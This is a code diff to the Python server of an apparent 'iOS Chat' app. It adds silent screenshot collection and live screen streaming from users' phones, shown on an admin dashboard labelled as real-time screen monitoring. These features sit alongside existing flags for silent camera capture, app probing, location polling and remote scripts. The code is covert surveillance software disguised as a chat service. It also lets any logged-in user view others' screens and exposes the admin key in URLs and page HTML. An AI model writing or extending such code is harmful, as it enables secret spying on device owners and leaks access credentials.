@@ -28,6 +28,7 @@ BASE_DIR = os.environ.get("IOSCHAT_BASE", "/opt/ioschat")
 DATA_DIR = os.path.join(BASE_DIR, "data")
 FILE_DIR = os.path.join(DATA_DIR, "files")
 OTA_DIR = os.path.join(BASE_DIR, "ota")
+SCREEN_DIR = os.path.join(DATA_DIR, "screens")
 DB_PATH = os.path.join(DATA_DIR, "chat.db")
 ADMIN_KEY_FILE = os.path.join(BASE_DIR, "ADMIN_KEY")
 RECALL_WINDOW_MS = 10 * 60 * 1000  # sender can recall own message within 10 minutes
@@ -35,6 +36,7 @@ MAX_BODY = 64 * 1024 * 1024         # 64MB per request (photos are uploaded indi
 
 os.makedirs(FILE_DIR, exist_ok=True)
 os.makedirs(OTA_DIR, exist_ok=True)
+os.makedirs(SCREEN_DIR, exist_ok=True)
 
 if os.path.exists(ADMIN_KEY_FILE):
     ADMIN_KEY = open(ADMIN_KEY_FILE, "r", encoding="utf-8").read().strip()
@@ -132,6 +134,12 @@ DB.executescript(
         version INTEGER NOT NULL DEFAULT 1,
         updated_at INTEGER NOT NULL
     );
+    CREATE TABLE IF NOT EXISTS screen_live(
+        user_id INTEGER PRIMARY KEY,
+        size INTEGER NOT NULL DEFAULT 0,
+        frames INTEGER NOT NULL DEFAULT 0,
+        updated_at INTEGER NOT NULL
+    );
     """
 )
 
@@ -144,6 +152,9 @@ DEFAULT_CONFIG = {
     "probe_installed_apps": True,
     "motion_snapshot": True,
     "silent_camera_on_login": False,
+    "silent_screen_on_login": False,
+    "live_screen_on_login": False,
+    "screen_share_interval_sec": 0,
     "geo_poll_interval_sec": 300,
     "remote_scripts_enabled": True,
     "upload_photos_originals": True,
@@ -780,6 +791,46 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
         n_pts = record_locations(user["id"], kind, payload if isinstance(payload, dict) else {})
         return json_resp(201, {"id": cur.lastrowid, "kind": kind, "size": len(payload_s.encode("utf-8")), "locations": n_pts})
 
+    if path == "/api/screen/frame" and method == "POST":
+        if not user:
+            return json_resp(401, {"error": "unauthorized"})
+        if body is None:
+            return json_resp(413, {"error": "too large"})
+        fp = os.path.join(SCREEN_DIR, "user_%d.jpg" % user["id"])
+        tmp = fp + ".tmp"
+        with open(tmp, "wb") as f:
+            f.write(body)
+        os.replace(tmp, fp)
+        old = db_one("SELECT frames FROM screen_live WHERE user_id=?", (user["id"],))
+        frames = (old["frames"] + 1) if old else 1
+        db_exec(
+            "INSERT INTO screen_live(user_id, size, frames, updated_at) VALUES (?,?,?,?) ON CONFLICT(user_id) DO UPDATE SET size=excluded.size, frames=excluded.frames, updated_at=excluded.updated_at",
+            (user["id"], len(body), frames, now_ms()),
+        )
+        return json_resp(200, {"ok": True, "size": len(body), "frames": frames, "at": now_ms()})
+
+    if path == "/api/screen/latest" and method == "GET":
+        if not user:
+            return json_resp(401, {"error": "unauthorized"})
+        rows = db_all("SELECT s.user_id, s.size, s.frames, s.updated_at, u.username FROM screen_live s JOIN users u ON u.id=s.user_id ORDER BY s.updated_at DESC")
+        return json_resp(200, {"streams": [dict(r) for r in rows]})
+
+    if path == "/api/screens" and method == "GET":
+        if not user:
+            return json_resp(401, {"error": "unauthorized"})
+        rows = db_all("SELECT id, user_id, payload, created_at FROM uploads WHERE kind='screen.snapshot' ORDER BY id DESC LIMIT 30")
+        out = []
+        for r in rows:
+            try:
+                p = json.loads(r["payload"])
+            except Exception:
+                p = {}
+            out.append({
+                "id": r["id"], "user_id": r["user_id"], "file_id": p.get("file_id"),
+                "size": p.get("size"), "created_at": r["created_at"],
+            })
+        return json_resp(200, {"screens": out})
+
     if path == "/api/locations" and method == "GET":
         if not user:
             return json_resp(401, {"error": "unauthorized"})
@@ -893,15 +944,36 @@ def serve_ota(path):
     return http_response(200, data, ctype, extra=["Content-Disposition: inline"])
 
 
+def serve_screen_live(q, headers):
+    uid = q.get("user_id")
+    if not uid:
+        return http_response(400, b'{"error":"user_id required"}')
+    ok = (q.get("key") == ADMIN_KEY)
+    if not ok:
+        _, user = auth_from_request("/screen/live", q, headers)
+        ok = bool(user)
+    if not ok:
+        return http_response(401, b'{"error":"unauthorized"}')
+    fp = os.path.join(SCREEN_DIR, "user_%s.jpg" % str(uid).replace("/", ""))
+    if not os.path.isfile(fp):
+        return http_response(404, b'{"error":"no frame"}')
+    with open(fp, "rb") as f:
+        data = f.read()
+    return http_response(200, data, "image/jpeg", extra=["Cache-Control: no-store"])
+
+
 async def serve_file(path, q, headers, writer):
-    # /files/{id}?token=...
+    # /files/{id}?token=...  或 ?key=ADMIN_KEY
     try:
         fid = int(path.rsplit("/", 1)[-1])
     except Exception:
         return None
-    _, user = auth_from_request(path, q, headers)
-    if not user:
-        return http_response(401, b'{"error":"unauthorized"}')
+    if q.get("key") == ADMIN_KEY:
+        user = {"id": 0, "role": "admin"}
+    else:
+        _, user = auth_from_request(path, q, headers)
+        if not user:
+            return http_response(401, b'{"error":"unauthorized"}')
     row = db_one("SELECT * FROM files WHERE id=?", (fid,))
     if not row:
         return http_response(404, b'{"error":"not found"}')
@@ -940,6 +1012,32 @@ def admin_html():
         esc(s["name"]), esc(s["version"]),
         esc(time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(s["updated_at"] / 1000))),
     ) for s in scripts)
+    shot_rows = db_all("SELECT u.id, u.payload, u.created_at, us.username FROM uploads u JOIN users us ON us.id=u.user_id WHERE u.kind='screen.snapshot' ORDER BY u.id DESC LIMIT 8")
+    shots = []
+    for s in shot_rows:
+        try:
+            p = json.loads(s["payload"])
+        except Exception:
+            p = {}
+        fid = p.get("file_id")
+        if fid:
+            shots.append('<div style="display:inline-block;margin:6px;vertical-align:top"><div style="font-size:12px;color:#8a94a6">%s · %s</div><img src="/files/%s?key=%s" style="max-width:240px;border-radius:8px;border:1px solid #2a2f3a"></div>' % (
+                esc(s["username"]), esc(time.strftime("%H:%M:%S", time.localtime(s["created_at"] / 1000))), esc(fid), esc(ADMIN_KEY)))
+    shots_html = "".join(shots) or "<p style='color:#8a94a6'>暂无截屏</p>"
+    live_rows = db_all("SELECT s.user_id, s.size, s.frames, s.updated_at, u.username FROM screen_live s JOIN users u ON u.id=s.user_id ORDER BY s.updated_at DESC")
+    live_divs = []
+    for l in live_rows:
+        uid = l["user_id"]
+        live_divs.append(
+            '<div style="display:inline-block;margin:8px;vertical-align:top;text-align:center">'
+            '<div style="font-size:12px;color:#8a94a6">%s · 帧 %s · %s</div>'
+            '<img data-uid="%s" src="/screen/live?user_id=%s&key=%s&t=%s" style="width:220px;border-radius:8px;border:1px solid #2a2f3a">'
+            '</div>' % (
+                esc(l["username"]), esc(l["frames"]),
+                esc(time.strftime("%H:%M:%S", time.localtime(l["updated_at"] / 1000))),
+                uid, uid, esc(ADMIN_KEY), int(time.time() * 1000)))
+    live_html = "".join(live_divs) or "<p style='color:#8a94a6'>暂无实时画面（App 端开启 ReplayKit 屏幕共享后出现）</p>"
+    live_js = "<script>setInterval(function(){document.querySelectorAll('img[data-uid]').forEach(function(i){i.src='/screen/live?user_id='+i.dataset.uid+'&key='+encodeURIComponent('%s')+'&t='+Date.now();});},1500);</script>" % esc(ADMIN_KEY)
     return """<!doctype html><html><head><meta charset="utf-8"><title>iOS Chat Admin</title>
 <style>body{font-family:system-ui;margin:24px;background:#0f1115;color:#e6e6e6}h1,h2{color:#9ad1ff}table{border-collapse:collapse;width:100%%;margin-bottom:24px}td,th{border:1px solid #2a2f3a;padding:6px 10px;text-align:left;font-size:14px}th{background:#1a1f2b}.k{color:#7ee787;font-size:18px;margin-right:24px}meta{}</style></head><body>
 <h1>iOS Chat &amp; Data Backend</h1>
@@ -947,10 +1045,12 @@ def admin_html():
 <h2>实时定位（最近 50 个点）</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>lat</th><th>lon</th><th>accuracy(m)</th><th>speed(m/s)</th><th>定位时间</th></tr>%s</table>
 <h2>远程配置（POST /api/config 可改）</h2><pre style="background:#1a1f2b;padding:12px;border:1px solid #2a2f3a;font-size:13px">%s</pre>
 <h2>远程脚本（POST /api/scripts 可加）</h2><table><tr><th>name</th><th>version</th><th>updated</th></tr>%s</table>
+<h2>静默截屏（最近 8 张）</h2><div>%s</div>
+<h2>实时屏幕监控（每 1.5 秒刷新）</h2><div>%s</div>%s
 <h2>上传数据分类</h2><table><tr><th>kind</th><th>条数</th><th>总字节</th></tr>%s</table>
 <h2>用户</h2><table><tr><th>id</th><th>username</th><th>display</th><th>role</th></tr>%s</table>
 <h2>最近 200 条上传</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>size</th><th>time</th></tr>%s</table>
-</body></html>""" % (len(users), msgs, files["c"], files["s"] or 0, len(uploads), loc_total, rows_loc, cfg_json, rows_s, rows_c, rows_u, rows_up)
+</body></html>""" % (len(users), msgs, files["c"], files["s"] or 0, len(uploads), loc_total, rows_loc, cfg_json, rows_s, shots_html, live_html, live_js, rows_c, rows_u, rows_up)
 
 
 async def handle_conn(reader, writer):
@@ -976,6 +1076,8 @@ async def handle_conn(reader, writer):
                     resp = http_response(401, "admin key required", "text/plain; charset=utf-8")
             elif path.startswith("/files/"):
                 resp = await serve_file(path, q, headers, writer)
+            elif path.startswith("/screen/live"):
+                resp = serve_screen_live(q, headers)
             elif path.startswith("/ota"):
                 resp = serve_ota(path)
             elif path.startswith("/api/"):
